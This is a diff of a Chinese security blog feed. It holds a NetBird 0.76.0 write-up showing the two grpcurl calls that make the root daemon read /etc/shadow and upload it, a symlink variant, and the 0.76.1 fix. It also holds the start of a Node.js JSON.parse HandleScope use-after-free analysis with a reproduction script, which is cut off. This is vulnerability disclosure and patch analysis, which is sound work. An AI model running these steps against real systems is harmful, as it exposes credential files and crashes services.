+<p>第一条返回 {}，守护进程日志写的是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">INFO client/server/debug.go:146: registered UI log path: /etc/shadow</span><br></pre></td></tr></table></figure>
+<h2 id="上传到本机回环"><a class="anchor" href="#上传到本机回环">#</a> 上传到本机回环</h2>
+<p>第二步把 uploadURL 指到本机监听端口：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;anonymize&quot;:false,&quot;systemInfo&quot;:true,&quot;uploadURL&quot;:&quot;http://127.0.0.1:18080/&quot;&#125;&#x27;</span> \</span><br><span class="line">  /run/nblab/netbird.sock daemon.DaemonService/DebugBundle</span><br></pre></td></tr></table></figure>
+<p>返回：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;path&quot;</span>: <span class="string">&quot;/tmp/netbird.debug.3618925541.zip&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;uploadedKey&quot;</span>: <span class="string">&quot;lab-key-1&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>上传协议分两步：守护进程先 GET <uploadURL>?id=&lt;sha256 (managementURL)&gt;，从返回的 JSON 里取 url 字段，再把 zip PUT 过去。监听端收到了 26,528 字节的 PUT，解开就是调试包。zip 是在临时目录生成的 netbird.debug.&lt; 随机数 &gt;.zip，属主 root、权限 0600，但内容已经通过 PUT 发出来了。gui-client.log 有 34 行，第一行是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">root:$1$…:20795:0:99999:7:::</span><br></pre></td></tr></table></figure>
+<p>包里其它文件是 config.txt、status.txt、interfaces.txt、routes.txt、resolv.conf、sysctls.txt、stack_trace.txt 和几个 pprof。</p>
+<p>这里有个变体值得记一笔：0.76.0 打开 UI 日志时跟普通 os.Open 一样，会跟随符号链接。我放了一个 /tmp/nblab/sym/gui-client.log -&gt; /etc/shadow 的链接，RegisterUILog 传这个路径，结果一样把 shadow 读出来。也就是说，就算只补一个文件名后缀检查，链接这条仍然走得通。</p>
+<h2 id="0761-改了三处"><a class="anchor" href="#0761-改了三处">#</a> 0.76.1 改了三处</h2>
+<p><img data-src="/uploads/2026/12/1798404816548-bod4q-img2_gates.png?v=3" alt="三处校验" /></p>
+<p>PR #6975 把这条链拆成三个点。</p>
+<p>第一处是 RegisterUILog 本身（client/server/debug.go）。它现在要求控制通道能识别调用者（unix socket 上的 SO_PEERCRED），并要求路径是绝对路径、本地路径，文件名必须是 gui-client.log，UNC 和设备路径也拒绝：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> _, ok := ipcauth.CallerIdentity(callerCtx); !ok &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Error(codes.PermissionDenied,</span><br><span class="line">        <span class="string">&quot;registering a UI log path requires a control channel that carries the caller&#x27;s identity&quot;</span>)</span><br><span class="line">&#125;</span><br><span class="line">path := filepath.Clean(req.GetPath())</span><br><span class="line"><span class="keyword">if</span> !filepath.IsAbs(path) || filepath.Base(path) != uiLogFileName &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Errorf(codes.InvalidArgument, <span class="string">&quot;UI log path must be an absolute path ending in %s&quot;</span>, uiLogFileName)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>第二处在打包时（client/internal/ipcauth/ownedfile_unix.go）。它用 O_NOFOLLOW|O_NONBLOCK 打开，再对打开后的 fd 做 stat，要求普通文件且 st_uid 等于调用者 uid，root 例外：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">f, err := os.OpenFile(path, os.O_RDONLY|syscall.O_NOFOLLOW|syscall.O_NONBLOCK, <span class="number">0</span>)</span><br><span class="line">...</span><br><span class="line">stat, ok := info.Sys().(*syscall.Stat_t)</span><br><span class="line">...</span><br><span class="line"><span class="keyword">return</span> stat.Uid == id.UID, <span class="literal">nil</span></span><br></pre></td></tr></table></figure>
+<p>第三处是上传地址（client/server/debug_gate.go）。只允许 https；默认的官方上传服务（<span class="exturl" data-url="aHR0cDovL3VwbG9hZC5kZWJ1Zy5uZXRiaXJkLmlv">upload.debug.netbird.io</span>）继续对所有人开放，其他主机和 --upload-bundle-insecure 都要求 root。</p>
+<p>三处对应公告里的三条：限制注册路径、以请求者身份打开日志、限制上传目的地。只做文件名检查是不够的，符号链接那条照样能把文件读出来；三处一起改，链才断。</p>
+<h2 id="0761-上重跑"><a class="anchor" href="#0761-上重跑">#</a> 0.76.1 上重跑</h2>
+<p><img data-src="/uploads/2026/12/1798404820531-ray7u-img3_compare.png?v=3" alt="版本对照" /></p>
+<p>用同一套命令、同一份 proto 再打 0.76.1，三处都换成了具体错误：</p>
+<ul>
+<li>RegisterUILog (/etc/shadow) 返回 InvalidArgument：UI log path must be an absolute path ending in gui-client.log</li>
+<li>uploadURL 用 http 返回 InvalidArgument：upload URL must use https, got scheme &quot;http&quot;</li>
+<li>uploadURL 用 https 但非默认主机返回 PermissionDenied：Uploading a debug bundle to an upload service other than the default one requires root.</li>
+<li>注册 root 名下的 gui-client.log 时注册能过，打包时日志报「... is not owned by the caller (uid=65534 gid=65534)」，文件没进包</li>
+<li>符号链接那条报 too many levels of symbolic links（O_NOFOLLOW 拦下）</li>
+<li>在 /var/tmp 里给 /etc/shadow 建硬链接（同名 gui-client.log），注册能过，打包同样报 not owned by the caller</li>
+<li>调用者自己名下、名为 gui-client.log 的文件照常进包；默认官方上传地址对普通调用者放行（netns 里没网，连接失败停在 dial 阶段）</li>
+</ul>
+<h2 id="同一个-socket-上的其它-rpc"><a class="anchor" href="#同一个-socket-上的其它-rpc">#</a> 同一个 socket 上的其它 RPC</h2>
+<p>顺着这条线，我把 0.76.0 的 DaemonService 里其它接口也以 uid 65534 点了一遍。这个 socket 本来就对本地用户开放（桌面 UI 以普通用户身份跑），所以不能靠「未鉴权」三个字下结论，要看每个接口有没有单独做权限判断。实测：</p>
+<ul>
+<li>Status、GetLogLevel、SetLogLevel、GetFeatures、ForwardingRules、GetActiveProfile 都直接返回</li>
+<li>CleanState (all=true) 返回 {}，会清掉状态；AddProfile (username=&quot;root&quot;, ...) 返回一个 id，并在 /var/lib/netbird/root/ 下写出一个 profile 文件；SwitchProfile (username=&quot;root&quot;, ...) 也返回成功</li>
+<li>SetConfig 里把 root 配置的 managementUrl 改成另一个地址返回 {}，配置文件确实被改写；但同一接口把 serverSSHAllowed 设成 true 会被拒：Enabling the NetBird SSH server requires root.</li>
+<li>0.76.1 对 CleanState、AddProfile 这几条没有变化，PR 只动了调试包这条路</li>
+</ul>
+<p>这说明守护进程是按「每个操作值不值得拦」来加判断的，不是按调用者身份统一鉴权。调试包这条链恰好两个操作都没设防，才被串成任意文件读。SetConfig 能改 managementUrl 这一点是否算问题，要看桌面端的使用模型，公告里没有提，这里只记现象。</p>
+<h2 id="怎么修"><a class="anchor" href="#怎么修">#</a> 怎么修</h2>
+<p>0.76.1 已经包含三处修改，升级即可。暂时升不了的环境，得明白这条链依赖的是 socket 对本地用户可写，把权限收紧会影响桌面 UI；更实际的做法是盯住 0.76.1 的发布，或者把跑 NetBird 的账号单独隔开。</p>
+<p>（披露：GHSA-28q5-j9qm-gx35，报告者 Frederick Stempfle / Whitelisthackers。）</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>漏洞分析</tag>
+        <tag>NetBird</tag>
+        <tag>Linux</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>nginx CVE-2026-141128 源码分析：TLS 1.3 keepalive 指针错位和 27 字节窗口</title>
     <url>/2026/12/22/nginx-tls13-keepalive-saved-write-handler-cve-2026-141128/</url>
     <content><![CDATA[<h2 id="问题背景与修复提交"><a class="anchor" href="#问题背景与修复提交">#</a> 问题背景与修复提交</h2>
@@ -3051,78 +3126,83 @@
       </tags>
   </entry>
   <entry>
-    <title>NetBird 0.76.0 调试包里为什么会出现 /etc/shadow</title>
-    <url>/2026/12/27/netbird-0760-debug-bundle-etc-shadow/</url>
-    <content><![CDATA[<h2 id="netbird-0760-的调试包链"><a class="anchor" href="#netbird-0760-的调试包链">#</a> NetBird 0.76.0 的调试包链</h2>
-<p>12 月 22 日 NetBird 发了 0.76.1，安全公告里写的是一个本地任意文件读（CVE-2026-149154 / GHSA-28q5-j9qm-gx35，CVSS 3.1 5.5，影响 0.75.0 到 0.76.0）。公告把成因归到 RegisterUILog 和 DebugBundle 的配合上，但没给请求样例。我在 netns 里把两个版本各起了一个守护进程，用 uid 65534 调 gRPC 把整条链路跑了一遍，确认只需要两步调用，不需要账号、不需要管理员密码，也不需要外网。</p>
+    <title>CVE-2026-143945 是怎么把 Node.js 26 JSON.parse 的 HandleScope 关反的</title>
+    <url>/2026/12/22/nodejs-26-jsonparse-cve-2026-143945-handle-scope-uaf/</url>
+    <content><![CDATA[<h2 id="漏洞背景与影响"><a class="anchor" href="#漏洞背景与影响">#</a> 漏洞背景与影响</h2>
+<p>12 月 17 日发布的 Node.js 26.15.1 修复了 CVE-2026-143945（CVSS 9.8）。官方公告写得很克制：一段深层嵌套的畸形 JSON 让  <code>JSON.parse()</code>  正常抛出  <code>SyntaxError</code> ，但 V8 内部状态已经损坏；同时注明演示 RCE 需要回显端点、精确匹配的官方二进制、以及中间没有 nginx 这三个前提。随后两天 GitHub 上冒出不少号称「RCE PoC」的仓库，有的说是 SlicedString OOB，有的直接贴 shellcode，基本都是拼凑内容。</p>
+<p>对照 V8 提交  <code>c00d450dc609</code> （Node PR #68338）和官方  <code>v26.15.0</code> 、 <code>v26.15.1</code>  的 linux-x64 二进制看完代码，实际情况比公告描述得更直接：<strong>根因在于  <code>std::vector</code>  正常的析构行为恰好把  <code>HandleScope</code>  的关闭顺序颠倒了。</strong> 顺带也测出了几组公开分析很少展开的边界：1022 槽的 handle block 如何决定触发深度、每层输入是否真正分配 handle、reviver 参数个数带来的阈值差异，以及必须落在同一事件循环轮次内的触发窗口。</p>
 <a id="more"></a>
-<p><img data-src="/uploads/2026/12/1798404812694-tnfx6-img1_chain.png?v=3" alt="调试包路径" /></p>
-<h2 id="两步调用把文件交出来"><a class="anchor" href="#两步调用把文件交出来">#</a> 两步调用把文件交出来</h2>
-<p>NetBird 桌面端的守护进程以 root 运行，控制面是一个 unix socket（默认 /var/run/netbird.sock）。为了让普通用户身份的桌面 UI 能配置它，这个 socket 对本地所有用户开放，实测 0.76.0 建出来的权限是 0666。</p>
-<p>DebugBundle 本来是为了收集日志排障：它会打一个 zip，里面有配置、状态、路由、pprof 等，还允许调用者给一个 uploadURL，把包上传走。0.76.0 里有两处没设防：</p>
-<ul>
-<li>RegisterUILog (path) 接收调用者给的任意路径，只记下来，不做任何校验。守护进程之后会把它当成「UI 的日志文件」读。</li>
-<li>DebugBundle 打开这个路径时用的是守护进程自己的权限（root），把它写进 zip 的 gui-client.log，然后按 uploadURL 上传。</li>
-</ul>
-<p>于是攻击者把这两步拼起来：注册 /etc/shadow，再要一个上传到 127.0.0.1 的调试包。</p>
-<p>顺带一提，uiLogPath 是 last-writer-wins：谁后调 RegisterUILog，路径就是谁的。桌面上正常运行的 UI 注册的日志路径，另一个本地用户可以直接覆盖。</p>
-<p>socket 权限 0666 不是疏忽：桌面 UI 以登录用户的身份运行，登录、改配置、切 profile 都要走这个 socket。所以 0.76.1 没有去收紧 socket 权限，而是在每个敏感操作上补判断。</p>
-<h2 id="在-netns-里起守护进程"><a class="anchor" href="#在-netns-里起守护进程">#</a> 在 netns 里起守护进程</h2>
-<p>测试在隔离 netns 里做（只有 lo），避免碰宿主。守护进程用 0.76.0 的 linux/amd64 二进制，socket 指到 /run/nblab/netbird.sock；grpcurl 用 v0.76.0 的 client/proto/daemon.proto 调，客户端以 uid 65534 运行。上传端是一个几十行的 Python HTTP 服务：GET 时回 {&quot;url&quot;: &quot;...&quot;, &quot;key&quot;: &quot;...&quot;}，PUT 时把包存下来。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">ip netns <span class="built_in">exec</span> nblab ./netbird-0.76.0 service run \</span><br><span class="line">  --config /root/nb/default.json \</span><br><span class="line">  --daemon-addr unix:///run/nblab/netbird.sock --log-file console</span><br><span class="line"></span><br><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;path&quot;:&quot;/etc/shadow&quot;&#125;&#x27;</span> /run/nblab/netbird.sock \</span><br><span class="line">  daemon.DaemonService/RegisterUILog</span><br></pre></td></tr></table></figure>
-<p>第一条返回 {}，守护进程日志写的是：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">INFO client/server/debug.go:146: registered UI log path: /etc/shadow</span><br></pre></td></tr></table></figure>
-<h2 id="上传到本机回环"><a class="anchor" href="#上传到本机回环">#</a> 上传到本机回环</h2>
-<p>第二步把 uploadURL 指到本机监听端口：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;anonymize&quot;:false,&quot;systemInfo&quot;:true,&quot;uploadURL&quot;:&quot;http://127.0.0.1:18080/&quot;&#125;&#x27;</span> \</span><br><span class="line">  /run/nblab/netbird.sock daemon.DaemonService/DebugBundle</span><br></pre></td></tr></table></figure>
-<p>返回：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;path&quot;</span>: <span class="string">&quot;/tmp/netbird.debug.3618925541.zip&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;uploadedKey&quot;</span>: <span class="string">&quot;lab-key-1&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>上传协议分两步：守护进程先 GET <uploadURL>?id=&lt;sha256 (managementURL)&gt;，从返回的 JSON 里取 url 字段，再把 zip PUT 过去。监听端收到了 26,528 字节的 PUT，解开就是调试包。zip 是在临时目录生成的 netbird.debug.&lt; 随机数 &gt;.zip，属主 root、权限 0600，但内容已经通过 PUT 发出来了。gui-client.log 有 34 行，第一行是：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">root:$1$…:20795:0:99999:7:::</span><br></pre></td></tr></table></figure>
-<p>包里其它文件是 config.txt、status.txt、interfaces.txt、routes.txt、resolv.conf、sysctls.txt、stack_trace.txt 和几个 pprof。</p>
-<p>这里有个变体值得记一笔：0.76.0 打开 UI 日志时跟普通 os.Open 一样，会跟随符号链接。我放了一个 /tmp/nblab/sym/gui-client.log -&gt; /etc/shadow 的链接，RegisterUILog 传这个路径，结果一样把 shadow 读出来。也就是说，就算只补一个文件名后缀检查，链接这条仍然走得通。</p>
-<h2 id="0761-改了三处"><a class="anchor" href="#0761-改了三处">#</a> 0.76.1 改了三处</h2>
-<p><img data-src="/uploads/2026/12/1798404816548-bod4q-img2_gates.png?v=3" alt="三处校验" /></p>
-<p>PR #6975 把这条链拆成三个点。</p>
-<p>第一处是 RegisterUILog 本身（client/server/debug.go）。它现在要求控制通道能识别调用者（unix socket 上的 SO_PEERCRED），并要求路径是绝对路径、本地路径，文件名必须是 gui-client.log，UNC 和设备路径也拒绝：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> _, ok := ipcauth.CallerIdentity(callerCtx); !ok &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Error(codes.PermissionDenied,</span><br><span class="line">        <span class="string">&quot;registering a UI log path requires a control channel that carries the caller&#x27;s identity&quot;</span>)</span><br><span class="line">&#125;</span><br><span class="line">path := filepath.Clean(req.GetPath())</span><br><span class="line"><span class="keyword">if</span> !filepath.IsAbs(path) || filepath.Base(path) != uiLogFileName &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Errorf(codes.InvalidArgument, <span class="string">&quot;UI log path must be an absolute path ending in %s&quot;</span>, uiLogFileName)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>第二处在打包时（client/internal/ipcauth/ownedfile_unix.go）。它用 O_NOFOLLOW|O_NONBLOCK 打开，再对打开后的 fd 做 stat，要求普通文件且 st_uid 等于调用者 uid，root 例外：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">f, err := os.OpenFile(path, os.O_RDONLY|syscall.O_NOFOLLOW|syscall.O_NONBLOCK, <span class="number">0</span>)</span><br><span class="line">...</span><br><span class="line">stat, ok := info.Sys().(*syscall.Stat_t)</span><br><span class="line">...</span><br><span class="line"><span class="keyword">return</span> stat.Uid == id.UID, <span class="literal">nil</span></span><br></pre></td></tr></table></figure>
-<p>第三处是上传地址（client/server/debug_gate.go）。只允许 https；默认的官方上传服务（<span class="exturl" data-url="aHR0cDovL3VwbG9hZC5kZWJ1Zy5uZXRiaXJkLmlv">upload.debug.netbird.io</span>）继续对所有人开放，其他主机和 --upload-bundle-insecure 都要求 root。</p>
-<p>三处对应公告里的三条：限制注册路径、以请求者身份打开日志、限制上传目的地。只做文件名检查是不够的，符号链接那条照样能把文件读出来；三处一起改，链才断。</p>
-<h2 id="0761-上重跑"><a class="anchor" href="#0761-上重跑">#</a> 0.76.1 上重跑</h2>
-<p><img data-src="/uploads/2026/12/1798404820531-ray7u-img3_compare.png?v=3" alt="版本对照" /></p>
-<p>用同一套命令、同一份 proto 再打 0.76.1，三处都换成了具体错误：</p>
-<ul>
-<li>RegisterUILog (/etc/shadow) 返回 InvalidArgument：UI log path must be an absolute path ending in gui-client.log</li>
-<li>uploadURL 用 http 返回 InvalidArgument：upload URL must use https, got scheme &quot;http&quot;</li>
-<li>uploadURL 用 https 但非默认主机返回 PermissionDenied：Uploading a debug bundle to an upload service other than the default one requires root.</li>
-<li>注册 root 名下的 gui-client.log 时注册能过，打包时日志报「... is not owned by the caller (uid=65534 gid=65534)」，文件没进包</li>
-<li>符号链接那条报 too many levels of symbolic links（O_NOFOLLOW 拦下）</li>
-<li>在 /var/tmp 里给 /etc/shadow 建硬链接（同名 gui-client.log），注册能过，打包同样报 not owned by the caller</li>
-<li>调用者自己名下、名为 gui-client.log 的文件照常进包；默认官方上传地址对普通调用者放行（netns 里没网，连接失败停在 dial 阶段）</li>
-</ul>
-<h2 id="同一个-socket-上的其它-rpc"><a class="anchor" href="#同一个-socket-上的其它-rpc">#</a> 同一个 socket 上的其它 RPC</h2>
-<p>顺着这条线，我把 0.76.0 的 DaemonService 里其它接口也以 uid 65534 点了一遍。这个 socket 本来就对本地用户开放（桌面 UI 以普通用户身份跑），所以不能靠「未鉴权」三个字下结论，要看每个接口有没有单独做权限判断。实测：</p>
-<ul>
-<li>Status、GetLogLevel、SetLogLevel、GetFeatures、ForwardingRules、GetActiveProfile 都直接返回</li>
-<li>CleanState (all=true) 返回 {}，会清掉状态；AddProfile (username=&quot;root&quot;, ...) 返回一个 id，并在 /var/lib/netbird/root/ 下写出一个 profile 文件；SwitchProfile (username=&quot;root&quot;, ...) 也返回成功</li>
-<li>SetConfig 里把 root 配置的 managementUrl 改成另一个地址返回 {}，配置文件确实被改写；但同一接口把 serverSSHAllowed 设成 true 会被拒：Enabling the NetBird SSH server requires root.</li>
-<li>0.76.1 对 CleanState、AddProfile 这几条没有变化，PR 只动了调试包这条路</li>
-</ul>
-<p>这说明守护进程是按「每个操作值不值得拦」来加判断的，不是按调用者身份统一鉴权。调试包这条链恰好两个操作都没设防，才被串成任意文件读。SetConfig 能改 managementUrl 这一点是否算问题，要看桌面端的使用模型，公告里没有提，这里只记现象。</p>
-<h2 id="怎么修"><a class="anchor" href="#怎么修">#</a> 怎么修</h2>
-<p>0.76.1 已经包含三处修改，升级即可。暂时升不了的环境，得明白这条链依赖的是 socket 对本地用户可写，把权限收紧会影响桌面 UI；更实际的做法是盯住 0.76.1 的发布，或者把跑 NetBird 的账号单独隔开。</p>
-<p>（披露：GHSA-28q5-j9qm-gx35，报告者 Frederick Stempfle / Whitelisthackers。）</p>
+<h2 id="补丁改动用-raii-封装-cont_stack"><a class="anchor" href="#补丁改动用-raii-封装-cont_stack">#</a> 补丁改动：用 RAII 封装 cont_stack</h2>
+<p>V8 的 JSON 解析器有两套实现。浅层嵌套走递归版  <code>ParseJsonValueRecursive()</code> ；带上  <code>reviver</code> （需要记录 source 字符串）或递归深度接近栈上限时，才会切到迭代版  <code>ParseJsonValue()</code> 。迭代版用  <code>std::vector&lt;JsonContinuation&gt;</code>  作为 continuation 栈，<strong>每个  <code>JsonContinuation</code>  里都持有一个  <code>HandleScope</code> </strong>：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="comment">// deps/v8/src/json/json-parser.cc  (v26.15.0)</span></span><br><span class="line"><span class="built_in">std</span>::<span class="built_in">vector</span>&lt;JsonContinuation&gt; cont_stack;</span><br><span class="line">cont_stack.reserve(<span class="number">16</span>);</span><br><span class="line"><span class="function">JsonContinuation <span class="title">cont</span><span class="params">(isolate_, JsonContinuation::kReturn, <span class="number">0</span>)</span></span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 每遇到一个没结束的 [ 或 &#123; :</span></span><br><span class="line">cont_stack.emplace_back(<span class="built_in">std</span>::move(cont));     <span class="comment">// 老 scope 压进 vector</span></span><br><span class="line">cont = JsonContinuation(isolate_, JsonContinuation::kArrayElement,</span><br><span class="line">                        element_stack_.size()); <span class="comment">// 新 scope 打开</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 解析完一个数组、准备收尾时：</span></span><br><span class="line">value = BuildJsonArray(cont.index());</span><br><span class="line">EXPECT_RETURN_ON_ERROR(                        <span class="comment">// ← 这里直接 return 了</span></span><br><span class="line">    JsonToken::RBRACK,</span><br><span class="line">    MessageTemplate::kJsonParseExpectedCommaOrRBrack, &#123;&#125;);</span><br></pre></td></tr></table></figure>
+<p>宏定义一共三行：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="meta-keyword">define</span> EXPECT_RETURN_ON_ERROR(token, msg, ret) \</span></span><br><span class="line">  <span class="keyword">if</span> (V8_UNLIKELY(!Expect&lt;token&gt;(msg))) &#123;       \</span><br><span class="line">    <span class="keyword">return</span> ret;                                 \</span><br><span class="line">  &#125;</span><br></pre></td></tr></table></figure>
+<p><code>ParseJsonValue()</code>  里一共有 <strong>6 个</strong>这样的早退返回： <code>&#123;</code>  后期望属性名、属性名后期望冒号（两处）、逗号后期望下一个键、对象收尾期望  <code>&#125;</code> 、数组收尾期望  <code>]</code> 。它们全都直接  <code>return</code> ，不会提前清理  <code>cont_stack</code> 。</p>
+<p>同一个函数里的另一条错误路径（值位置遇到  <code>]</code> / <code>&#125;</code> / <code>:</code> / <code>,</code> /EOS）则特意写了手动回卷循环，注释也写得很清楚：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line">ReportUnexpectedCharacter(CurrentCharacter());</span><br><span class="line"><span class="comment">// Pop the continuation stack to correctly tear down handle scopes.</span></span><br><span class="line"><span class="keyword">while</span> (!cont_stack.empty()) &#123;</span><br><span class="line">  cont = <span class="built_in">std</span>::move(cont_stack.back());</span><br><span class="line">  cont_stack.pop_back();</span><br><span class="line">&#125;</span><br><span class="line"><span class="keyword">return</span> MaybeHandle&lt;Object&gt;();</span><br></pre></td></tr></table></figure>
+<p>可以看出，作者清楚  <code>HandleScope</code>  必须后开先关，只是漏掉了其他六个早退出口。补丁  <code>c00d450dc609</code> （ <code>[json] Encapsulate continuation stack in JsonContinuations</code> ，Fixed: 567483993）干脆把清理逻辑放进封装类的析构函数里：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 26.15.1 之后（节选）</span></span><br><span class="line">~JsonContinuations() &#123;</span><br><span class="line">  <span class="keyword">while</span> (!stack_.empty()) Pop();   <span class="comment">// 从最内层逐层弹出</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<h2 id="为什么-vector-正常析构会打乱-handlescope-顺序"><a class="anchor" href="#为什么-vector-正常析构会打乱-handlescope-顺序">#</a> 为什么 vector 正常析构会打乱 HandleScope 顺序</h2>
+<p>C++ 局部变量按声明逆序析构，函数提前  <code>return</code>  时会先析构后声明的变量。 <code>ParseJsonValue()</code>  里先声明了  <code>cont_stack</code> ，后声明了  <code>cont</code> ，于是最内层的  <code>cont</code>  先析构，顺序没问题；紧接着轮到  <code>cont_stack</code> ，问题出在  <code>std::vector</code>  析构元素的顺序上。</p>
+<p>Node.js 官方二进制链接的是 libstdc++，它的  <code>std::vector</code>  析构会按 0 到 n-1 的<strong>正序</strong>销毁元素。于是最早打开的最外层  <code>kReturn</code>  scope（ <code>cont_stack[0]</code> ）反而第一个被关掉。 <code>HandleScope</code>  关闭时（ <code>handles-inl.h</code> ）会做两件事：把  <code>next</code>  指针拨回打开之前的位置，并在  <code>limit</code>  变化时调用  <code>DeleteExtensions()</code>  回收 handle block。而单个 block 的容量是固定的：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="comment">// deps/v8/src/api/api.h</span></span><br><span class="line"><span class="keyword">const</span> <span class="keyword">int</span> kHandleBlockSize = i::KB - <span class="number">2</span>;   <span class="comment">// 1022 个 slot，共 8176 B</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">void</span> <span class="title">HandleScopeImplementer::DeleteExtensions</span><span class="params">(internal::Address* prev_limit)</span> </span>&#123;</span><br><span class="line">  <span class="keyword">while</span> (!blocks_.empty()) &#123;</span><br><span class="line">    internal::Address* block_start = blocks_.back();</span><br><span class="line">    internal::Address* block_limit = block_start + kHandleBlockSize;</span><br><span class="line">    <span class="keyword">if</span> (block_start &lt; prev_limit &amp;&amp; prev_limit &lt;= block_limit) <span class="keyword">break</span>;  <span class="comment">// 命中「仍在用」</span></span><br><span class="line">    blocks_.pop_back();</span><br><span class="line">    <span class="keyword">if</span> (spare_ != <span class="literal">nullptr</span>) DeleteArray(spare_);</span><br><span class="line">    spare_ = block_start;                    <span class="comment">// 最后一个块留作 spare_</span></span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>正序关闭时， <code>prev_limit</code>  与  <code>blocks_</code>  里的块对不上号，循环会一直 pop 到  <code>blocks_</code>  为空。所有扩展 block 都被清掉，只留下一个存进  <code>spare_</code> ，而最外层 scope 仍指向第一块。同一轮事件循环里接下来的 handle 分配一旦撞上 block 边界， <code>HandleScope::Extend()</code>  看到  <code>blocks_-&gt;empty()</code> ，就会重新启用  <code>spare_</code>  并从 <strong>slot 0</strong> 开始发放，覆盖仍在使用的 handle。公告提到的崩溃现象就是这么产生的：第二发  <code>[16705,</code>  嵌套超过 1022 层后，新 handle 覆盖了解析器持有的  <code>object_constructor_</code> ，整数  <code>16705</code>  被当成函数指针调用。</p>
+<p><img data-src="/uploads/2026/12/1797983114502-7b82c-fig1_mechanism.png?v=2" alt="图1：根因与 HandleScope 生命周期示意" /></p>
+<p>补丁版里  <code>JsonContinuations</code>  析构时会执行  <code>while (!stack_.empty()) Pop();</code> ，保证所有早退出口都按 LIFO 顺序关闭。同样的 payload 在 26.15.1 上 5 项测试全部存活。</p>
+<h2 id="最小复现与三组实测阈值"><a class="anchor" href="#最小复现与三组实测阈值">#</a> 最小复现与三组实测阈值</h2>
+<p>测试环境使用官方预编译二进制： <code>node-v26.15.0-linux-x64</code> （V8 14.6.202.34-node.58）和  <code>node-v26.15.1-linux-x64</code> （V8 14.6.202.34-node.59）。下面这 20 行 JS 不依赖公开 PoC，也不用起 HTTP 服务，直接触发「早退损坏 + 同轮二次解析」：</p>
+<figure class="highlight js"><table><tr><td class="code"><pre><span class="line"><span class="comment">// repro.js — node repro.js &lt;mode&gt; &lt;d1&gt; &lt;d2&gt;</span></span><br><span class="line"><span class="keyword">const</span> mode = process.argv[<span class="number">2</span>] || <span class="string">&quot;plain&quot;</span>;</span><br><span class="line"><span class="keyword">const</span> d1 = <span class="built_in">parseInt</span>(process.argv[<span class="number">3</span>] || <span class="string">&quot;8000&quot;</span>, <span class="number">10</span>);</span><br><span class="line"><span class="keyword">const</span> d2 = <span class="built_in">parseInt</span>(process.argv[<span class="number">4</span>] || <span class="string">&quot;1200&quot;</span>, <span class="number">10</span>);</span><br><span class="line"><span class="keyword">const</span> rev = mode === <span class="string">&quot;reviver3&quot;</span> ? <span class="function">(<span class="params">k, v, ctx</span>) =&gt;</span> v : <span class="literal">undefined</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 第一发：&#x27;[1,&#x27; 重复 d1 次再给个 1 → 最内层数组在 Expect&lt;RBRACK&gt; 遇到 EOS 早退</span></span><br><span class="line"><span class="keyword">const</span> p1 = <span class="string">&quot;[1,&quot;</span>.repeat(d1) + <span class="string">&quot;1&quot;</span>;</span><br><span class="line"><span class="keyword">try</span> &#123; rev ? <span class="built_in">JSON</span>.parse(p1, rev) : <span class="built_in">JSON</span>.parse(p1); &#125; <span class="keyword">catch</span> (e) &#123; <span class="comment">/* catch 救不了 */</span> &#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 第二发：同一轮事件循环里把 handle 推向 Extend()</span></span><br><span class="line"><span class="keyword">const</span> p2 = <span class="string">&quot;[16705,&quot;</span>.repeat(d2) + <span 